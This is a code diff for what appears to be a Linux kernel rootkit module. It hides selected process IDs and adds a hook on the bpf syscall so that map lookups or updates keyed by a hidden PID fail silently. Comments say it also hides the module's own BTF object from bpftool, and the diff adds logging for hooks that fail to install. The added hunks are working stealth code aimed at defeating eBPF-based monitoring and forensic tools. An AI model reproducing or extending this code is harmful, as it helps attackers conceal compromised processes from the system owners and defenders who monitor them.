@@ -138,14 +138,6 @@ static inline bool is_obf_config_map(const struct bpf_map *map)
 
 static void *config_map_va = NULL;
 
-static notrace inline u64 read_obf_key_va(void)
-{
-    void *va = READ_ONCE(config_map_va);
-    if (!va || (unsigned long)va < PAGE_SIZE)
-        return 0ULL;
-    return READ_ONCE(*(u64 *)va);
-}
-
 static notrace inline bool should_hide_pid_by_int(int pid)
 {
     return is_hidden_pid(pid);
@@ -173,14 +165,14 @@ static notrace inline bool should_hide_pid_fast_nmi(int pid)
     if (count > MAX_HIDDEN_PIDS)
         count = MAX_HIDDEN_PIDS;
     for (i = 0; i < count; i++)
-        if (READ_ONCE(hidden_pids[i]) == pid)
+        if (nch_hidden_pid_at(i) == pid)
             return true;
 
     count = READ_ONCE(child_count);
     if (count > MAX_CHILD_PIDS)
         count = MAX_CHILD_PIDS;
     for (i = 0; i < count; i++)
-        if (READ_ONCE(child_pids[i]) == pid)
+        if (nch_child_pid_at(i) == pid)
             return true;
 
     return false;
@@ -959,6 +951,34 @@ static notrace asmlinkage long hook_bpf(const struct pt_regs *regs)
 
     if (!orig_bpf) return -ENOSYS;
 
+    /* v8.9 (C29): a hidden pid must not be stashed in a bpf map key.
+     * The helper hooks (bpf_map_lookup_elem/update) only see calls made
+     * from BPF programs; the raw syscall path goes straight to
+     * map->ops->map_lookup_elem and bypasses them. Intercept the
+     * syscall commands here and read the first 4 bytes of the user
+     * key directly: a hidden pid (or hidden child/thread) key gets
+     * lookup -ENOENT / update silent no-op. No fd resolution — the
+     * syscall-path map fd can fail to resolve under fdget and the
+     * false-positive surface (an unrelated u32 key equal to a hidden
+     * pid) is far smaller than the leak it closes. */
+    cmd = (int)regs->di;
+    uattr = (union bpf_attr __user *)(unsigned long)regs->si;
+    if ((cmd == BPF_MAP_LOOKUP_ELEM || cmd == BPF_MAP_UPDATE_ELEM) && uattr) {
+        u64 key_ptr = 0;
+        u32 kv = 0;
+        /* Diagnosed 2026-12-19 (810091e probe, run 50529139885): the
+         * chain fires and reads cleanly on every kernel; the 5.4-6.1
+         * "leak" was the C29 test itself passing freed ctypes buffers
+         * (kv 0 on 5.4-6.1, stale-but-intact on 6.8/6.12). Test fixed;
+         * probes removed. */
+        int g1 = get_user(key_ptr, &uattr->key);
+        int g2 = g1 ? -1 : get_user(kv, (u32 __user *)(unsigned long)key_ptr);
+        bool hide = (!g1 && !g2 && kv > 0 && kv < PID_MAX_VALUE)
+                    ? should_hide_any_pid_by_int((int)kv) : false;
+        if (!g1 && key_ptr && !g2 && kv > 0 && kv < PID_MAX_VALUE && hide)
+            return cmd == BPF_MAP_LOOKUP_ELEM ? -ENOENT : 0;
+    }
+
     /* v8.9 (F7): filter BTF enumeration commands so bpftool btf list
      * does not expose our module's BTF object via the idr walk. */
     hidden = READ_ONCE(nch_hidden_btf_id);
@@ -1065,7 +1085,18 @@ notrace int bpf_hook_init(void)
 
     for (i = 0; i < ARRAY_SIZE(hooks); i++) {
         ret = fh_install_hook(&hooks[i]);
-        if (ret == 0) installed++;
+        if (ret == 0) {
+            installed++;
+        } else {
+            /* Same diagnosis aid as fh_install_hooks_optional: a skipped
+             * row is a fail-open feature with no other trace (pr_debug
+             * never reaches dmesg). C29 on Debian 12 6.1 / Ubuntu 22.04
+             * 5.15 looked exactly like this — hook armed per kallsyms but
+             * the syscall filter never fired, with nothing in the log. */
+            hooks[i].address = 0;
+            hooks[i].installed = false;
+            pr_err("nch: bpf hook %s skipped (err %d)\n", hooks[i].name, ret);
+        }
     }
 
     if (installed == 0) return -ENOENT;
